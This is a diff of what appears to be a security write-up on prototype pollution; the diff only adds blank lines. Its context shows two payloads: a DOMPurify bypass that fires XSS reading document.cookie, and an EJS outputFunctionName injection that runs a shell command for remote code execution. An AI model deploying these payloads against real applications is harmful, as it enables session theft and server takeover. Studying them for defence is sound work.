@@ -127,6 +127,7 @@ Content-Type: application/json
 ```
 
 After polluting ALLOWED_ATTR:
+
 ```html
 <img src=x onerror=alert(document.cookie)>
 → DOMPurify now ALLOWS onerror → XSS fires
@@ -144,6 +145,7 @@ Content-Type: application/json
 ```
 
 When the server renders ANY EJS template after pollution:
+
 ```
 outputFunctionName = "x;process.mainModule.require('child_process').execSync('id');s"
 → RCE
